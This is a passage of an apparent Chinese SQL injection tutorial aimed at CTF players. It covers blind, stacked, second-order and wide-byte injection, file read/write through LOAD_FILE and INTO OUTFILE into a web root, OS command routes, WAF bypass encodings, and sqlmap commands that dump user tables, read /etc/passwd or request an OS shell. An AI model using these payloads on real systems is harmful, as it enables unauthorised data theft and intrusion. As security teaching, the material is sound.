+<p>布尔盲注不依赖页面直接显示查询结果，而是观察<strong>条件为真和为假时页面的差异</strong>，例如：</p>
+<ul>
+<li>是否出现某个固定字符串；</li>
+<li>HTTP 状态码是否不同；</li>
+<li>页面长度、跳转位置是否不同；</li>
+<li>是否查询到记录。</li>
+</ul>
+<p>常用条件：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">1</span><span class="string">&#x27; AND length(database())=8-- -</span></span><br><span class="line"><span class="string">?id=1&#x27;</span> <span class="keyword">AND</span> ascii(substr(database(),<span class="number">1</span>,<span class="number">1</span>))<span class="operator">&gt;</span><span class="number">100</span><span class="comment">-- -</span></span><br><span class="line">?id<span class="operator">=</span><span class="number">1</span><span class="string">&#x27; AND substr(database(),1,1)=&#x27;</span>s<span class="string">&#x27;-- -</span></span><br></pre></td></tr></table></figure>
+<p>提取字符时可以使用二分法，减少请求次数：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">判断第 1 个字符的 ASCII 值是否大于 100</span><br><span class="line">→ 根据结果缩小到 32～100 或 101～126</span><br><span class="line">→ 重复直到确定具体值</span><br></pre></td></tr></table></figure>
+<p>布尔盲注中，<code>AND</code> 的条件必须对注入点当前行生效。如果原始 <code>id=1</code> 不存在，页面可能始终为空；可以换成存在的 <code>id</code>，或用 <code>OR</code> 让条件可控。不同 WAF 对 <code>AND</code>、<code>OR</code> 的限制不同，可以结合后面介绍的等价写法。</p>
+<h3><span id="33-时间盲注"> 3.3 时间盲注</span></h3>
+<p>时间盲注同样不依赖回显，通过延时函数判断条件真假：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">1</span><span class="string">&#x27; AND IF(ASCII(SUBSTR(database(),1,1))&gt;100,SLEEP(2),0)-- -</span></span><br></pre></td></tr></table></figure>
+<p>若条件为真，响应会延迟约 2 秒。也可以使用 <code>BENCHMARK()</code>：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">1</span><span class="string">&#x27; AND IF(ASCII(SUBSTR(database(),1,1))&gt;100,</span></span><br><span class="line"><span class="string">              BENCHMARK(5000000,SHA1(&#x27;</span>test<span class="string">&#x27;)),0)-- -</span></span><br></pre></td></tr></table></figure>
+<p>注意：</p>
+<ul>
+<li>先测试一个必然为真和必然为假的条件，确认当前网络环境下延时是否明显；</li>
+<li>延时不宜过长，CTF 中一般使用 1～3 秒，并对多次请求取一致性判断；</li>
+<li><code>SLEEP()</code> 在某些场景下可能被过滤，或响应时间受数据库负载影响；</li>
+<li>时间盲注请求量大，尽量使用二分法、按段提取或 sqlmap 自动化。</li>
+</ul>
+<h3><span id="34-堆叠注入"> 3.4 堆叠注入</span></h3>
+<p>堆叠注入是指在原查询后通过分号追加新的 SQL 语句：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">1</span><span class="string">&#x27;; SELECT SLEEP(2)-- -</span></span><br></pre></td></tr></table></figure>
+<p>或者执行更新：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">1</span><span class="string">&#x27;; UPDATE users SET password=&#x27;</span>changed<span class="string">&#x27; WHERE id=2;-- -</span></span><br></pre></td></tr></table></figure>
+<p>是否能够堆叠，取决于数据库和客户端 API，而不只是 SQL 写法：</p>
+<ul>
+<li>MySQL 的 <code>mysqli_query()</code> 通常只执行单条语句；<code>mysqli_multi_query()</code> 才支持多语句；</li>
+<li>PDO 在 MySQL 模拟预处理、且未关闭多语句选项等条件下，可能允许堆叠；使用原生预处理时行为不同；</li>
+<li>SQL Server 的许多连接方式支持多语句；</li>
+<li>PostgreSQL 的简单查询协议可以执行多语句，取决于驱动；</li>
+<li>SQLite 可以通过支持多语句的接口执行多条 SQL。</li>
+</ul>
+<p>堆叠语句通常没有直接回显，因此可以用 <code>SELECT SLEEP()</code>、报错、写文件或修改数据后再查询来验证。CTF 中需要先判断后端调用的是哪个 API，不要仅凭输入了分号就认定可以堆叠。</p>
+<h3><span id="35-二次注入"> 3.5 二次注入</span></h3>
+<p>二次注入的特点是：<strong>第一次输入时数据被安全地存起来了，第二次从数据库取出后却被不安全地拼接。</strong></p>
+<p>例如注册时：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$stmt</span> = <span class="variable">$pdo</span>-&gt;<span class="title function_ invoke__">prepare</span>(<span class="string">&#x27;INSERT INTO users(username, password) VALUES (?, ?)&#x27;</span>);</span><br><span class="line"><span class="variable">$stmt</span>-&gt;<span class="title function_ invoke__">execute</span>([<span class="variable">$_POST</span>[<span class="string">&#x27;username&#x27;</span>], <span class="title function_ invoke__">password_hash</span>(<span class="variable">$_POST</span>[<span class="string">&#x27;password&#x27;</span>], PASSWORD_DEFAULT)]);</span><br></pre></td></tr></table></figure>
+<p>密码修改页面却写成：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$username</span> = <span class="variable">$row</span>[<span class="string">&#x27;username&#x27;</span>]; <span class="comment">// 从数据库取出，之前可能存入了 admin&#x27;--</span></span><br><span class="line"><span class="variable">$sql</span> = <span class="string">&quot;UPDATE users SET password=&#x27;<span class="subst">$newPassword</span>&#x27; WHERE username=&#x27;<span class="subst">$username</span>&#x27;&quot;</span>;</span><br></pre></td></tr></table></figure>
+<p>攻击者可以注册一个带单引号的用户名，等它被取出并拼接到更新、查询或统计语句中时再触发注入。常见的触发位置有：</p>
+<ul>
+<li>修改密码、修改资料；</li>
+<li>后台用户管理、日志查询；</li>
+<li>订单、评论等先存后查的业务；</li>
+<li>缓存、队列和定时任务中的二次处理。</li>
+</ul>
+<p>排查二次注入要跟随数据流，不能只看输入点的转义。</p>
+<h3><span id="36-宽字节注入"> 3.6 宽字节注入</span></h3>
+<p>宽字节注入常见于 GBK、Big5 等多字节字符集与转义函数配合不当的环境。</p>
+<p>例如，在 GBK 连接下，输入：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">%df&#x27;</span><br></pre></td></tr></table></figure>
+<p>如果应用使用不考虑字符集的转义方式，单引号前会被加上反斜杠，字节序列变成：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">%df%5c%27</span><br></pre></td></tr></table></figure>
+<p>其中 <code>%df%5c</code> 在 GBK 中可能组成一个汉字，剩下的 <code>%27</code> 又变回了单引号，从而绕过转义：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="operator">%</span>df<span class="string">&#x27; OR 1=1-- -</span></span><br></pre></td></tr></table></figure>
+<p>这一利用依赖以下条件：</p>
+<ul>
+<li>连接字符集是 GBK 等多字节字符集；</li>
+<li>应用使用 <code>addslashes()</code> 等不考虑字符集的转义方式，或转义时的字符集与实际解析不一致；</li>
+<li>数据库和 PHP 之间的字符集配置存在错位。</li>
+</ul>
+<p>使用参数化查询可以从根源上避免这类问题。如果是遗留项目，应确保连接字符集与数据库一致，并使用对应数据库扩展提供的、能感知字符集的转义函数，而不是把 <code>addslashes()</code> 当成通用防护。</p>
+<h3><span id="37-文件读取-文件写入与命令执行"> 3.7 文件读取、文件写入与命令执行</span></h3>
+<p>在 MySQL 中，文件读写主要由 <code>LOAD_FILE()</code> 和 <code>SELECT ... INTO OUTFILE/DUMPFILE</code> 提供，需要同时满足权限、配置和操作系统文件权限等条件。</p>
+<p>先查看数据库配置：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SHOW</span> VARIABLES <span class="keyword">LIKE</span> <span class="string">&#x27;secure_file_priv&#x27;</span>;</span><br></pre></td></tr></table></figure>
+<p><code>secure_file_priv</code> 的含义：</p>
+<ul>
+<li>为空：没有目录限制；</li>
+<li>为一个目录路径：只能在指定目录内导入/导出；</li>
+<li>为 <code>NULL</code>：禁用文件导入/导出。</li>
+</ul>
+<p>读取文件：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">-1</span><span class="string">&#x27; UNION SELECT 1,hex(load_file(&#x27;</span><span class="operator">/</span>etc<span class="operator">/</span>passwd<span class="string">&#x27;)),3-- -</span></span><br></pre></td></tr></table></figure>
+<p><code>LOAD_FILE()</code> 通常需要 <code>FILE</code> 权限，文件对数据库进程可读，并且文件大小不宜超过 <code>max_allowed_packet</code>。某些环境还会受到 <code>secure_file_priv</code> 限制。</p>
+<p>写入文件：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> <span class="string">&#x27;&lt;?php echo &quot;file-write-ok&quot;; ?&gt;&#x27;</span> <span class="keyword">INTO</span> OUTFILE <span class="string">&#x27;/var/www/html/probe.php&#x27;</span>;</span><br></pre></td></tr></table></figure>
+<p>如果通过联合查询写入：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">-1</span><span class="string">&#x27; UNION SELECT 1,&#x27;</span><span class="operator">&lt;</span>?php echo &quot;file-write-ok&quot;; ?<span class="operator">&gt;</span><span class="string">&#x27;,3</span></span><br><span class="line"><span class="string">INTO OUTFILE &#x27;</span><span class="operator">/</span>var<span class="operator">/</span>www<span class="operator">/</span>html<span class="operator">/</span>probe.php<span class="string">&#x27;-- -</span></span><br></pre></td></tr></table></figure>
+<p>注意，联合查询会按结果列写入分隔符，生成的文件可能不是“纯净”的 PHP 代码；<code>INTO DUMPFILE</code> 不添加列分隔符，但只写入一行数据。实际利用时还需要考虑：</p>
+<ul>
+<li>当前数据库用户是否有 <code>FILE</code> 权限；</li>
+<li><code>secure_file_priv</code> 是否允许目标目录；</li>
+<li>目标文件是否已经存在，<code>INTO OUTFILE</code> 不能覆盖已存在的文件；</li>
+<li>MySQL 进程对目标目录是否有写权限；</li>
+<li>Web 服务器是否会把该目录下的文件作为 PHP 执行。</li>
+</ul>
+<p>如果写入点是 Web 根目录，写入内容会被 Web 服务器执行，就可能进一步发展为命令执行。CTF 中这类题目通常还会要求知道网站的绝对路径、绕过文件存在性检查，或者结合日志、上传和解析漏洞。</p>
+<p>在数据库层面，其他数据库也有各自的高权限功能：</p>
+<ul>
+<li>SQL Server：<code>xp_cmdshell</code> 在启用且当前账号具备足够权限时可执行系统命令；</li>
+<li>PostgreSQL：<code>COPY ... TO/FROM PROGRAM</code> 可在满足超级用户等条件时执行程序；</li>
+<li>Oracle：可借助 Java、调度任务或存储过程等功能，但利用条件更复杂；</li>
+<li>MySQL：除写 Web 文件外，还可能通过 UDF、插件目录等途径执行命令，但需要 <code>FILE</code> 等权限和对应环境，UDF 并不是 MySQL 的标准内置功能。</li>
+</ul>
+<p>自动化工具中的 <code>--os-shell</code>、<code>--file-read</code>、<code>--file-write</code> 也是围绕这些条件和能力工作的，具体是否成功要以目标权限和环境为准。</p>
+<h2><span id="四-过滤与-waf-绕过"> 四、过滤与 WAF 绕过</span></h2>
+<h3><span id="41-常见变形"> 4.1 常见变形</span></h3>
+<p>遇到过滤时，先判断过滤发生在哪一层：应用代码、Web 服务器、WAF，还是数据库本身。不同层的规则、大小写处理和 URL 解码次数都可能不同。</p>
+<p>CTF 中常见的等价变形包括：</p>
+<table>
+<thead>
+<tr>
+<th>被过滤的内容</th>
+<th>可测试的替代写法</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>空格</td>
+<td><code>/**/</code>、<code>%09</code>、<code>%0a</code>、<code>%0d</code>，或 URL 中的 <code>+</code></td>
+</tr>
+<tr>
+<td><code>AND</code> / <code>OR</code></td>
+<td><code>&amp;&amp;</code>、<code>||</code>、<code>XOR</code></td>
+</tr>
+<tr>
+<td><code>=</code> / 比较符</td>
+<td><code>LIKE</code>、<code>REGEXP</code>、<code>BETWEEN</code>、<code>IN</code>、<code>IS</code></td>
+</tr>
+<tr>
+<td><code>SUBSTR()</code></td>
+<td><code>SUBSTRING()</code>、<code>MID()</code>、<code>LEFT()</code>、<code>RIGHT()</code></td>
+</tr>
+<tr>
+<td><code>SLEEP()</code></td>
+<td><code>BENCHMARK()</code>、重查询</td>
+</tr>
+<tr>
+<td><code>#</code></td>
+<td><code>-- </code>、<code>/* */</code> 配合闭合</td>
+</tr>
+<tr>
+<td><code>UNION SELECT</code></td>
+<td>大小写变化、<code>UNION ALL SELECT</code>、数据库版本注释</td>
+</tr>
+<tr>
+<td><code>information_schema</code></td>
+<td><code>mysql.innodb_table_stats</code>、<code>performance_schema</code>、无列名查询</td>
+</tr>
+<tr>
+<td>单引号</td>
+<td>十六进制字面量、<code>CHAR()</code>、<code>UNHEX()</code></td>
+</tr>
+<tr>
+<td>逗号</td>
+<td><code>SUBSTRING(str FROM pos FOR len)</code>、<code>LIMIT count OFFSET offset</code></td>
+</tr>
+</tbody>
+</table>
+<p>常见的编码和拆分方式：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">UNION SELECT      → UnIoN SeLeCt</span><br><span class="line">UNION SELECT      → UNION%0ASELECT</span><br><span class="line">UNION SELECT      → UNION/**/SELECT</span><br><span class="line">&#x27;admin&#x27;           → 0x61646d696e</span><br><span class="line">&#x27;admin&#x27;           → CHAR(97,100,109,105,110)</span><br><span class="line">#                 → --%20</span><br><span class="line">空格              → %20、%09、/**/</span><br></pre></td></tr></table></figure>
+<p>MySQL 还支持版本注释，例如：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">/*!50000UNION*/</span> <span class="keyword">SELECT</span> <span class="number">1</span>,<span class="number">2</span>,<span class="number">3</span></span><br></pre></td></tr></table></figure>
+<p>版本注释是否可用，取决于 WAF 是否把它整体当作注释，以及数据库版本是否满足注释中的数字条件。如果应用做的是非递归的黑名单替换，还可能通过双写关键字绕过，例如某些实现中 <code>oorr</code> 经过一次删除 <code>or</code> 后会留下 <code>or</code>。这种技巧完全取决于具体过滤代码，不能作为通用公式。</p>
+<h3><span id="42-绕过-information_schema"> 4.2 绕过 <code>information_schema</code></span></h3>
+<p>当 <code>information_schema</code> 被过滤时，可以尝试从其他系统表获取表名。在 MySQL 8 中，<code>mysql.innodb_table_stats</code> 常被使用：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> group_concat(table_name)</span><br><span class="line"><span class="keyword">FROM</span> mysql.innodb_table_stats</span><br><span class="line"><span class="keyword">WHERE</span> database_name<span class="operator">=</span>database();</span><br></pre></td></tr></table></figure>
+<p>不同版本、不同存储引擎和权限下，可用的系统表不同，表名也不一定完整（例如视图可能不在其中）。可以再尝试 <code>performance_schema</code> 中的统计表，或直接对表名做盲注枚举。</p>
+<p>如果表名已知但列名未知，可以使用“无列名”查询，通过第一个 <code>SELECT</code> 为列起别名，再联合目标的 <code>SELECT *</code>。假设目标表正好有 3 列：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">-1</span><span class="string">&#x27; UNION SELECT 1,</span></span><br><span class="line"><span class="string">  (SELECT group_concat(b) FROM</span></span><br><span class="line"><span class="string">    (SELECT 1,2,3 b UNION SELECT * FROM users LIMIT 1,100)x),</span></span><br><span class="line"><span class="string">  3-- -</span></span><br></pre></td></tr></table></figure>
+<p>内层的 <code>SELECT 1,2,3 b</code> 给第 3 列起了别名 <code>b</code>，<code>UNION SELECT * FROM users</code> 后，第 3 列的数据都可以通过 <code>b</code> 读取；<code>LIMIT 1,100</code> 跳过第一条占位记录，只保留目标表的记录。实际使用时要把列数调整为目标表的列数。</p>
+<h3><span id="43-少用逗号-引号或空格"> 4.3 少用逗号、引号或空格</span></h3>
+<p>当逗号被过滤时：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">SUBSTR(database(),<span class="number">1</span>,<span class="number">1</span>)</span><br><span class="line"><span class="comment">-- 可改写为</span></span><br><span class="line"><span class="built_in">SUBSTRING</span>(database() <span class="keyword">FROM</span> <span class="number">1</span> <span class="keyword">FOR</span> <span class="number">1</span>)</span><br></pre></td></tr></table></figure>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">LIMIT <span class="number">0</span>,<span class="number">1</span></span><br><span class="line"><span class="comment">-- 可改写为</span></span><br><span class="line">LIMIT <span class="number">1</span> <span class="keyword">OFFSET</span> <span class="number">0</span></span><br></pre></td></tr></table></figure>
+<p>引号被过滤时，可以用十六进制或字符函数构造字符串：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="number">0x7365637572697479</span>       <span class="comment">-- security</span></span><br><span class="line"><span class="type">CHAR</span>(<span class="number">115</span>,<span class="number">101</span>,<span class="number">99</span>,<span class="number">117</span>,<span class="number">114</span>,<span class="number">105</span>,<span class="number">116</span>,<span class="number">121</span>)</span><br></pre></td></tr></table></figure>
+<p>但要注意，函数名、括号和运算符也可能在 WAF 的规则里；需要根据实际过滤逐项测试，而不是一次性堆叠所有变形。</p>
+<h3><span id="44-注意-url-编码层次"> 4.4 注意 URL 编码层次</span></h3>
+<ul>
+<li><code>#</code> 在 URL 中表示片段，需要写成 <code>%23</code>；</li>
+<li>空格可以写成 <code>%20</code>；表单或某些场景中 <code>+</code> 会被解码为空格；</li>
+<li>如果应用或 WAF 会解码两次，可以测试双重 URL 编码；</li>
+<li>JSON、Cookie 和请求头中不一定使用表单编码，需要按实际传输格式处理；</li>
+<li>有些过滤会把 <code>%00</code>、换行等控制字符去掉，构造时要先确认数据是否被截断。</li>
+</ul>
+<h3><span id="45-sqlmap-的-tamper-脚本"> 4.5 sqlmap 的 tamper 脚本</span></h3>
+<p>sqlmap 提供了一些用于变形 payload 的 tamper 脚本，例如：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">sqlmap -r request.txt --batch \</span><br><span class="line">  --tamper=space2comment,between,randomcase,charencode</span><br></pre></td></tr></table></figure>
+<p>常见脚本的作用：</p>
+<ul>
+<li><code>space2comment</code>：将空格替换为注释；</li>
+<li><code>between</code>：将比较关系改写为 <code>BETWEEN</code> 形式；</li>
+<li><code>randomcase</code>：随机改变关键字大小写；</li>
+<li><code>charencode</code>：对字符做 URL 编码；</li>
+<li><code>charunicodeencode</code>、<code>percentage</code> 等：针对特定过滤和字符进行处理。</li>
+</ul>
+<p>不同脚本可能互相影响，也可能破坏原本可用的 payload；应先在本地或测试环境逐步验证。WAF 的规则不是固定的，tamper 脚本只能作为辅助。</p>
+<h2><span id="五-sqlmap-的使用"> 五、sqlmap 的使用</span></h2>
+<p>sqlmap 是自动化检测和利用 SQL 注入的常用工具。它能自动完成数据库指纹识别、注入类型测试、数据枚举和部分高权限操作；但手工分析仍然是必须的，尤其是在有自定义过滤、非标准参数或复杂 JSON 请求时。</p>
+<h3><span id="51-准备请求"> 5.1 准备请求</span></h3>
+<p>最简单的方式是直接指定 URL：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sqlmap -u <span class="string">&quot;http://target.tld/item.php?id=1&quot;</span> --batch</span><br></pre></td></tr></table></figure>
+<p>更推荐把 Burp Suite 中捕获的请求保存成文本文件，再用 <code>-r</code> 交给 sqlmap；这样可以保留 Cookie、请求头、POST 数据和请求方法：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sqlmap -r request.txt --batch</span><br></pre></td></tr></table></figure>
+<p>POST 参数也可以直接指定：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">sqlmap -u <span class="string">&quot;http://target.tld/login.php&quot;</span> \</span><br><span class="line">  --data=<span class="string">&quot;username=test&amp;password=test&quot;</span> --batch</span><br></pre></td></tr></table></figure>
+<p>带 Cookie 或自定义请求头时：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">sqlmap -u <span class="string">&quot;http://target.tld/item.php?id=1&quot;</span> \</span><br><span class="line">  --cookie=<span class="string">&quot;PHPSESSID=YOUR_SESSION&quot;</span> \</span><br><span class="line">  --headers=<span class="string">&quot;X-Forwarded-For: 127.0.0.1&quot;</span> --batch</span><br></pre></td></tr></table></figure>
+<h3><span id="52-常用命令"> 5.2 常用命令</span></h3>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 识别数据库</span></span><br><span class="line">sqlmap -u <span class="string">&quot;http://target.tld/item.php?id=1&quot;</span> --batch --dbs</span><br><span class="line"></span><br><span class="line"><span class="comment"># 指定数据库后枚举表</span></span><br><span class="line">sqlmap -u <span class="string">&quot;http://target.tld/item.php?id=1&quot;</span> --batch -D app --tables</span><br><span class="line"></span><br><span class="line"><span class="comment"># 枚举列</span></span><br><span class="line">sqlmap -u <span class="string">&quot;http://target.tld/item.php?id=1&quot;</span> --batch -D app -T <span class="built_in">users</span> --columns</span><br><span class="line"></span><br><span class="line"><span class="comment"># 读取指定列</span></span><br><span class="line">sqlmap -u <span class="string">&quot;http://target.tld/item.php?id=1&quot;</span> --batch \</span><br><span class="line">  -D app -T <span class="built_in">users</span> -C <span class="built_in">id</span>,username,password --dump</span><br><span class="line"></span><br><span class="line"><span class="comment"># 从保存的请求文件中检测</span></span><br><span class="line">sqlmap -r request.txt --batch --level=3 --risk=2</span><br></pre></td></tr></table></figure>
+<p>常用选项：</p>
+<table>
+<thead>
+<tr>
+<th>选项</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>--dbs</code></td>
+<td>枚举数据库</td>
+</tr>
+<tr>
+<td><code>-D</code> / <code>-T</code> / <code>-C</code></td>
+<td>指定数据库、表、列</td>
+</tr>
+<tr>
+<td><code>--tables</code> / <code>--columns</code> / <code>--dump</code></td>
+<td>枚举表、列或导出数据</td>
+</tr>
+<tr>
+<td><code>--technique=BEUST</code></td>
+<td>限定测试的注入技术；<code>Q</code> 表示内联查询</td>
+</tr>
+<tr>
+<td><code>--level=1..5</code></td>
+<td>测试的广度和深度</td>
+</tr>
+<tr>
+<td><code>--risk=1..3</code></td>
+<td>风险等级，越高可能使用越重或更具侵入性的测试</td>
+</tr>
+<tr>
+<td><code>--batch</code></td>
+<td>使用默认选项，不交互确认</td>
+</tr>
+<tr>
+<td><code>--dbms=mysql</code></td>
+<td>指定后端数据库，减少无关测试</td>
+</tr>
+<tr>
+<td><code>--threads=N</code></td>
+<td>并发线程数</td>
+</tr>
+<tr>
+<td><code>--time-sec=2</code></td>
+<td>时间盲注使用的延时秒数</td>
+</tr>
+<tr>
+<td><code>--delay=0.5</code></td>
+<td>每次请求之间的延迟</td>
+</tr>
+<tr>
+<td><code>--tamper=...</code></td>
+<td>应用变形脚本</td>
+</tr>
+<tr>
+<td><code>--flush-session</code></td>
+<td>清除已有会话缓存，重新测试</td>
+</tr>
+<tr>
+<td><code>--string</code> / <code>--not-string</code></td>
+<td>手工指定用于判断真假响应的字符串</td>
+</tr>
+<tr>
+<td><code>--sql-shell</code></td>
+<td>获得交互式 SQL 执行环境</td>
+</tr>
+<tr>
+<td><code>--os-shell</code></td>
+<td>尝试获取系统命令执行环境，依赖数据库权限和配置</td>
+</tr>
+<tr>
+<td><code>--file-read</code> / <code>--file-write</code> / <code>--file-dest</code></td>
+<td>读取或写入数据库服务器上的文件</td>
+</tr>
+</tbody>
+</table>
+<p>例：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">sqlmap -r request.txt --batch --technique=U --dbms=mysql</span><br><span class="line">sqlmap -r request.txt --batch --file-read=/etc/passwd</span><br><span class="line">sqlmap -r request.txt --batch --sql-shell</span><br></pre></td></tr></table></figure>
+<p><code>--technique=BEUST</code> 中的字母含义：</p>
+<ul>
+<li><code>B</code>：Boolean-based blind，布尔盲注；</li>
+<li><code>E</code>：Error-based，报错注入；</li>
+<li><code>U</code>：UNION query-based，联合查询注入；</li>
+<li><code>S</code>：Stacked queries，堆叠查询；</li>
+<li><code>T</code>：Time-based blind，时间盲注；</li>
+<li><code>Q</code>：Inline queries，内联查询。</li>
+</ul>
+<h3><span id="53-使用建议"> 5.3 使用建议</span></h3>
+<ul>
+<li><code>--risk=3</code> 可能执行更重或具有写入性质的测试，不要在数据重要的环境随意使用。</li>
+<li><code>--dump-all</code> 会导出大量数据，耗时且容易造成干扰；优先指定数据库、表、列。</li>
+<li><code>--os-shell</code> 不是“必杀技”，它依赖数据库权限、文件系统权限、数据库配置和 Web 目录知识。</li>
+<li>如果参数位置是 JSON、文件名或特殊编码，手工构造或自定义 tamper 往往比默认扫描更有效。</li>
+<li>遇到二次注入、非幂等接口或会修改数据的参数时，自动化工具可能无法发现，必须结合源码和业务流程。</li>
+</ul>
+<h2><span id="六-不同数据库的差异"> 六、不同数据库的差异</span></h2>
+<h3><span id="61-指纹识别"> 6.1 指纹识别</span></h3>
+<p>CTF 中可以从以下位置判断数据库类型：</p>
+<ul>
+<li>报错信息中的驱动名、函数名和错误码；</li>
+<li>页面特征、默认端口、HTTP 响应头；</li>
+<li><code>version()</code>、<code>@@version</code>、<code>sqlite_version()</code> 等函数的返回值；</li>
+<li>注释语法和字符串连接方式；</li>
+<li>已知源码中的数据库扩展、连接字符串和 ORM。</li>
+</ul>
+<p>常见指纹查询：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">-- MySQL / MariaDB</span></span><br><span class="line"><span class="keyword">SELECT</span> @<span class="variable">@version</span>, database(), <span class="keyword">user</span>();</span><br><span class="line"></span><br><span class="line"><span class="comment">-- SQL Server</span></span><br><span class="line"><span class="keyword">SELECT</span> @<span class="variable">@version</span>, DB_NAME(), <span class="built_in">SYSTEM_USER</span>;</span><br><span class="line"></span><br><span class="line"><span class="comment">-- PostgreSQL</span></span><br><span class="line"><span class="keyword">SELECT</span> version(), current_database(), <span class="built_in">current_user</span>;</span><br><span class="line"></span><br><span class="line"><span class="comment">-- Oracle</span></span><br><span class="line"><span class="keyword">SELECT</span> banner <span class="keyword">FROM</span> v$version;</span><br><span class="line"><span class="keyword">SELECT</span> <span class="keyword">USER</span> <span class="keyword">FROM</span> dual;</span><br><span class="line"></span><br><span class="line"><span class="comment">-- SQLite</span></span><br><span class="line"><span class="keyword">SELECT</span> sqlite_version();</span><br><span class="line"><span class="keyword">SELECT</span> name, <span class="keyword">sql</span> <span class="keyword">FROM</span> sqlite_master <span class="keyword">WHERE</span> type<span class="operator">=</span><span class="string">&#x27;table&#x27;</span>;</span><br></pre></td></tr></table></figure>
+<h3><span id="62-语法对比"> 6.2 语法对比</span></h3>
+<table>
+<thead>
+<tr>
+<th>数据库</th>
+<th>注释</th>
+<th>字符串连接</th>
+<th>延时/等待</th>
+<th>元数据</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>MySQL / MariaDB</td>
+<td><code>#</code>、<code>-- </code>、<code>/* */</code></td>
+<td><code>CONCAT()</code></td>
+<td><code>SLEEP()</code>、<code>BENCHMARK()</code></td>
